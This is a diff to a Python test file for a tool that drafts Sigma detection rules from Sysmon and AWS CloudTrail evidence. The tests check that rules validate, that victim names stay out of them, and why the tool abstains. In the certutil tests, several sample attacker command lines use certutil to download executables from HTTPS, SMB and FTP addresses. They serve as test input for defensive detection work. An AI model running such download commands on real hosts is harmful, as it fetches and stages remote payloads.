@@ -53,10 +53,36 @@ def test_generation_is_deterministic():
     assert [c["sigma_yaml"] for c in a["candidates"]] == [c["sigma_yaml"] for c in b["candidates"]]
 
 
-def test_identity_and_cloud_findings_abstain_with_reasons():
+def test_identity_and_cloud_findings_get_a_cloudtrail_rule_or_a_reason():
     out = _run(S.scenario_a_identity_cloud())
-    assert out["candidates"] == []
-    assert {a["reason_code"] for a in out["abstentions"]} == {"LOGSOURCE_NOT_CATALOGUED", "AGGREGATION_NOT_SUPPORTED"}
+    assert [c["technique_id"] for c in out["candidates"]] == ["T1098.003"]
+    assert {a["technique_id"]: a["reason_code"] for a in out["abstentions"]} == {
+        "T1136.003": "ROUTINE_ADMIN_ACTION", "T1621": "AGGREGATION_NOT_SUPPORTED"}
+
+
+def test_the_cloudtrail_rule_is_validated_and_keeps_the_principal_out():
+    c = next(c for c in _run(S.scenario_a_identity_cloud())["candidates"] if c["technique_id"] == "T1098.003")
+    assert c["state"] == "VALIDATED" and c["rule"]["logsource"] == {"product": "aws", "service": "cloudtrail"}
+    assert all(t["passed"] for t in c["tests"]) and sum(t["kind"] == "negative" for t in c["tests"]) == 3
+    detection = yaml.safe_dump(c["rule"]["detection"]).lower()
+    for victim_value in ("alice", "svc-backup2", "acct-prod-01"):
+        assert victim_value not in detection
+    assert c["false_positive_assessment"]["band"] == "LOWER_RISK_UNMEASURED"
+
+
+def _with_cloud_change(action, role):
+    records = S.scenario_a_identity_cloud()
+    change = next(r for r in records if r["evidence_type"] == "cloud.config_change")
+    change["data"]["action"], change["data"]["role"] = action, role
+    return records
+
+
+def test_a_routine_policy_or_another_providers_call_gets_no_cloud_rule():
+    routine = _run(_with_cloud_change("AttachUserPolicy", "ReadOnlyAccess"))
+    assert ("T1098.003", "NO_PORTABLE_DISCRIMINATOR") in {(a["technique_id"], a["reason_code"]) for a in routine["abstentions"]}
+    azure = _run(_with_cloud_change("Add role assignment", "Owner"))
+    assert ("T1098.003", "LOGSOURCE_NOT_CATALOGUED") in {(a["technique_id"], a["reason_code"]) for a in azure["abstentions"]}
+    assert not any(c["technique_id"] == "T1098.003" for c in routine["candidates"] + azure["candidates"])
 
 
 def test_insufficient_or_contradictory_evidence_gets_no_rule():
@@ -232,3 +258,42 @@ def test_certutil_download_becomes_a_rule_without_the_url():
     assert "198.51.100.7" not in detection and "public" not in detection and "carol" not in detection
     assert c["false_positive_assessment"]["band"] == "LOWER_RISK_UNMEASURED"
     assert not rule_matches(c["rule"], {"Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -urlcache * delete"})
+
+
+@pytest.mark.parametrize("cmd", ["certutil -urlcache * delete", "certutil -urlcache -split -f \\\\10.0.0.5\\share\\a.exe a.exe",
+                                 "certutil -urlcache -f ftp://192.0.2.4/a.exe a.exe"])
+def test_certutil_without_a_web_address_abstains_instead_of_a_failing_draft(cmd):
+    out = _run([_sysmon(1, Image="C:\\Windows\\System32\\certutil.exe", CommandLine=cmd, ParentImage="C:\\Windows\\System32\\cmd.exe")])
+    assert not any(c["technique_id"] == "T1105" for c in out["candidates"])
+    assert ("T1105", "NO_WEB_ADDRESS") in {(a["technique_id"], a["reason_code"]) for a in out["abstentions"]}
+
+
+def test_certutil_uses_the_event_that_has_the_address():
+    out = _run([_sysmon(1, Image="C:\\Windows\\System32\\certutil.exe", CommandLine="certutil -urlcache * delete", ParentImage="C:\\x\\cmd.exe"),
+                _sysmon(2, Image="C:\\Windows\\System32\\certutil.exe", CommandLine="certutil -urlcache -f https://198.51.100.9/t.exe t.exe",
+                        ParentImage="C:\\x\\cmd.exe")])
+    c = next(c for c in out["candidates"] if c["technique_id"] == "T1105")
+    assert c["state"] == "VALIDATED" and "https://198.51.100.9" in c["tests"][0]["event"]["CommandLine"]
+
+
+def test_a_victim_name_inside_a_generic_constant_is_not_called_machine_specific():
+    out = _run([_sysmon(1, Image="C:\\Windows\\System32\\cmd.exe", CommandLine="cmd.exe", ParentImage=WMI)])
+    c = next(c for c in out["candidates"] if c["technique_id"] == "T1047")
+    assert c["false_positive_assessment"]["band"] == "LOWER_RISK_UNMEASURED"
+    records = _with_cloud_change("AttachUserPolicy", "AdministratorAccess")
+    for r in records:
+        if r["evidence_type"].startswith("cloud."):
+            r["data"]["actor"] = "admin"
+    cloud = next(c for c in _run(records)["candidates"] if c["technique_id"] == "T1098.003")
+    assert cloud["false_positive_assessment"]["band"] == "LOWER_RISK_UNMEASURED"
+
+
+def test_the_cloud_template_finds_the_qualifying_call_and_names_the_right_reason():
+    records = S.scenario_a_identity_cloud()
+    change = next(r for r in records if r["evidence_type"] == "cloud.config_change")
+    extra = {**change, "data": {**change["data"], "action": "PutUserPolicy", "role": "inline-x"},
+             "event_time": "2026-11-03T09:13:00Z", "evidence_id": "ct-put"}
+    out = _run(records[:-1] + [extra, change])
+    assert any(c["technique_id"] == "T1098.003" for c in out["candidates"])
+    only_put = _run(_with_cloud_change("PutUserPolicy", "inline-x"))
+    assert ("T1098.003", "NO_TEMPLATE") in {(a["technique_id"], a["reason_code"]) for a in only_put["abstentions"]}
